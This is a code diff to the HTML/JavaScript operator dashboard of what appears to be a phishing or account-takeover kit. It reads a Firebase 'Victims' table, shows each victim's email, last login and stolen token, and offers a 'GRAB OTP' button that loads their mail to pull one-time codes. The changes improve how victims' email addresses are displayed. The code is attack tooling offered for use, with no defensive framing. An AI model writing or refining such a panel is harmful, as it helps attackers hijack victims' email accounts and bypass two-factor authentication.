@@ -25,7 +25,7 @@
         <h3>Connected Victims</h3>
         <table id="vTable">
             <thead><tr><th>Email ID</th><th>Last Login</th><th>Action</th></tr></thead>
-            <tbody></tbody>
+            <tbody id="vBody"></tbody>
         </table>
     </div>
 
@@ -46,15 +46,16 @@
         firebase.initializeApp(firebaseConfig);
         const db = firebase.database();
 
-        // REAL-TIME FETCH:- Ye part check karega ki koi login hua ya nahi
         db.ref('Victims').on('value', snapshot => {
             const data = snapshot.val();
-            const tbody = document.querySelector('#vTable tbody');
+            const tbody = document.getElementById('vBody');
             tbody.innerHTML = "";
             if(data) {
-                for(let email in data) {
-                    tbody.innerHTML += `<tr><td>${email}</td><td>${data[email].lastLogin}</td>
-                    <td><button class="btn-view" onclick="loadMails('${email}', '${data[email].token}')">GRAB OTP</button></td></tr>`;
+                for(let key in data) {
+                    // Restore original email by replacing underscore back to dot
+                    const realEmail = data[key].originalEmail || key.replace(/_/g, '.');
+                    tbody.innerHTML += `<tr><td>${realEmail}</td><td>${data[key].lastLogin}</td>
+                    <td><button class="btn-view" onclick="loadMails('${realEmail}', '${data[key].token}')">GRAB OTP</button></td></tr>`;
                 }
             } else {
                 tbody.innerHTML = "<tr><td colspan='3' style='text-align:center'>No one has logged in yet.</td></tr>";
